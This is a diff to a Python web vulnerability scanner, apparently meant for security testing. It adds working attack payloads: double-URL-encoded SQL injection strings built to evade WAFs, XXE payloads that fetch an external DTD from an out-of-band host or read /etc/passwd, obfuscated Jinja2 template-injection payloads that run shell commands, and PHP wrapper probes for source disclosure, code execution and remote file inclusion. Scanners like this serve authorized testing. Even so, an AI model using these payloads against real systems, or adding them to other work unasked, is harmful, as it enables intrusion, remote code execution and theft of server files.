@@ -14,6 +14,7 @@ Covers:
 """
 
 import requests
+import base64
 import uuid
 import re
 import json
@@ -354,6 +355,9 @@ SQLI_PAYLOADS += [
     ("' UNION%0aSELECT NULL--", "waf_union_newline"),
     ("'%55NION%20SELECT NULL--", "waf_union_encoded"),
     ("' oR/**/1=1--", "waf_case_comment"),
+    ("%2527%2520OR%25201%253D1--", "waf_double_url_or"),
+    ("%2527%2520UNION%2520SELECT%2520NULL--", "waf_double_url_union"),
+    ("%25%32%37%25%32%30OR%25%32%30%31%25%33%44%25%33%31--", "waf_full_double_url"),
     # NoSQL operators.
     ('{"$where":"sleep(3000)"}', "nosql_where_sleep"),
     ('{"$regex":".*"}', "nosql_regex"),
@@ -504,6 +508,18 @@ XXE_PAYLOADS = [
     # XInclude (bypass external entity controls)
     ('<foo xmlns:xi="http://www.w3.org/2001/XInclude">'
      '<xi:include parse="text" href="file:///etc/passwd"/></foo>', "xinclude"),
+
+    # External DTD (OOB exfiltration / callback).
+    ('<?xml version="1.0"?><!DOCTYPE foo ['
+     '<!ENTITY % xxe SYSTEM "http://OOB_DOMAIN/evil.dtd">%xxe;]>'
+     '<foo>test</foo>', "external_dtd_oob"),
+
+    # Error-based exfiltration: parse error embeds the file content.
+    ('<?xml version="1.0"?><!DOCTYPE foo ['
+     '<!ENTITY % file SYSTEM "file:///etc/passwd">'
+     '<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM '
+     '\'file:///nonexistent/%file;\'>">%eval;%error;]>'
+     '<foo>x</foo>', "error_based_lfi"),
 ]
 
 def test_xxe(url: str, session: requests.Session, oob=None):
@@ -515,7 +531,7 @@ def test_xxe(url: str, session: requests.Session, oob=None):
     ]
 
     for ctype in xml_content_types:
-        for payload, label in XXE_PAYLOADS[:4]:
+        for payload, label in XXE_PAYLOADS[:8]:
             try:
                 r = session.post(url, data=payload,
                                  headers={"Content-Type": ctype},
@@ -547,17 +563,24 @@ def test_xxe(url: str, session: requests.Session, oob=None):
         payload = ('<?xml version="1.0"?><!DOCTYPE foo ['
                    f'<!ENTITY xxe SYSTEM "{oob.url(token)}">]>'
                    '<foo>&xxe;</foo>')
+        dtd_token = oob.token("xxe-dtd")
+        dtd_payload = ('<?xml version="1.0"?><!DOCTYPE foo ['
+                       f'<!ENTITY % xxe SYSTEM "{oob.url(dtd_token)}">%xxe;]>'
+                       '<foo>test</foo>')
         for ctype in xml_content_types:
-            try:
-                session.post(url, data=payload,
-                             headers={"Content-Type": ctype},
-                             verify=False, timeout=10)
-            except Exception:  # noqa: BLE001
-                pass
-        hit = oob.wait(token, timeout=10)
-        if hit:
-            finding("CRITICAL", "Blind XXE confirmed via OOB", url,
-                    payload[:100], json.dumps(hit)[:400])
+            for item in (payload, dtd_payload):
+                try:
+                    session.post(url, data=item,
+                                 headers={"Content-Type": ctype},
+                                 verify=False, timeout=10)
+                except Exception:  # noqa: BLE001
+                    pass
+        for probe_token, label in ((token, "external entity"),
+                                   (dtd_token, "external DTD")):
+            hit = oob.wait(probe_token, timeout=10)
+            if hit:
+                finding("CRITICAL", f"Blind XXE confirmed via OOB ({label})",
+                        url, dtd_payload[:100], json.dumps(hit)[:400])
 
 
 def test_xxe_svg_upload(url: str, session: requests.Session, oob=None):
@@ -614,6 +637,11 @@ SSTI_RCE = {
         "{{''.__class__.__mro__[1].__subclasses__()}}",
         "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
         "{%import os%}{{os.popen('id').read()}}",
+        "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+        "{{lipsum.__globals__['os'].popen('id').read()}}",
+        "{{joiner.__init__.__globals__.os.popen('id').read()}}",
+        "{{namespace.__init__.__globals__.os.popen('id').read()}}",
+        "{{request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}",
     ],
     "Twig": [
         "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}",
@@ -641,6 +669,8 @@ SSTI_RCE = {
         "#set($x=$class.inspect('java.lang.Runtime'))",
     ],
 }
+
+SSTI_ERROR_PROBE = "${{<%[%'\"}}%\\."
 
 SSTI_DETECTION += [
     ("{{7331*3}}", "21993", "Jinja2/Twig"),
@@ -717,6 +747,23 @@ def test_ssti(url: str, session: requests.Session, params: List[Dict]):
             except Exception:
                 pass
 
+        try:
+            probe = "${{<%[%'\"}}%\\."
+            if param["type"] == "get":
+                r = session.get(_with_param(url, param["name"], probe),
+                                verify=False, timeout=8)
+            else:
+                r = session.post(url, data={param["name"]: probe},
+                                 verify=False, timeout=8)
+            if r.status_code >= 500 and any(
+                    word in (r.text or "").lower()
+                    for word in ("template", "syntax error", "parse error",
+                                 "unexpected token")):
+                finding("MEDIUM", f"SSTI parser error (candidate): {param['name']}",
+                        url, probe, (r.text or "")[:250])
+        except Exception:
+            pass
+
 
 # ─────────────────────────────────────────────────────────
 # Path Traversal / LFI
@@ -780,6 +827,73 @@ PATH_TRAVERSAL_PAYLOADS += [
     "....//....//....//etc/passwd",
     "/%2e%2e/%2e%2e/etc/passwd",
 ]
+
+def test_php_wrappers(url: str, session: requests.Session, params: List[Dict],
+                     oob=None, oob_domain: str = None):
+    """Prove PHP filter source disclosure and wrapper code execution."""
+    marker = "rt" + uuid.uuid4().hex[:10]
+    names = list({p["name"] for p in params} | set(FILE_PARAMS))[:8]
+    for param in names:
+        # php://filter source disclosure
+        payload = "php://filter/convert.base64-encode/resource=index.php"
+        try:
+            r = session.get(_with_param(url, param, payload), verify=False,
+                            timeout=8)
+            body = r.text or ""
+            source = "<?php" in body
+            if not source:
+                match = re.search(r"[A-Za-z0-9+/]{80,}={0,2}", body)
+                if match:
+                    try:
+                        source = b"<?php" in base64.b64decode(match.group(0))
+                    except Exception:
+                        source = False
+            if source:
+                finding("CRITICAL", f"PHP filter source disclosure: {param}",
+                        _with_param(url, param, payload), payload,
+                        body[:300])
+        except Exception:
+            pass
+
+        # php://input execution; body must be valid PHP.
+        php = f'<?php echo "{marker}"; ?>'
+        try:
+            r = session.post(url, params={param: "php://input"}, data=php,
+                             verify=False, timeout=8)
+            if marker in (r.text or ""):
+                finding("CRITICAL", f"PHP php://input execution: {param}", url,
+                        "php://input", (r.text or "")[:300])
+        except Exception:
+            pass
+
+        # data:// execution fallback.
+        encoded = base64.b64encode(php.encode()).decode()
+        data_url = f"data://text/plain;base64,{encoded}"
+        try:
+            r = session.get(_with_param(url, param, data_url), verify=False,
+                            timeout=8)
+            if marker in (r.text or ""):
+                finding("CRITICAL", f"PHP data:// execution: {param}",
+                        _with_param(url, param, data_url), data_url,
+                        (r.text or "")[:300])
+        except Exception:
+            pass
+
+    if oob_domain:
+        token = oob.token("rfi") if oob is not None else marker
+        payload = f"http://{token}.{oob_domain}/rfi.txt"
+        for param in names[:4]:
+            try:
+                session.get(_with_param(url, param, payload), verify=False,
+                            timeout=8)
+            except Exception:
+                pass
+        if oob is not None:
+            hit = oob.wait(token, timeout=10)
+            if hit:
+                finding("CRITICAL", "Remote file inclusion confirmed via OOB",
+                        url, payload, json.dumps(hit)[:400])
+
 
 def test_path_traversal(url: str, session: requests.Session, params: List[Dict]):
     """Test for path traversal and LFI."""
@@ -983,6 +1097,8 @@ def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
         test_xxe(target, session, oob=oob)
         test_ssti(target, session, params)
         test_path_traversal(target, session, params)
+        test_php_wrappers(target, session, params, oob=oob,
+                          oob_domain=oob_domain)
         test_crlf(target, session)
         test_open_redirect(target, session, oob=oob)
         test_host_header_injection(target, session, oob_domain)
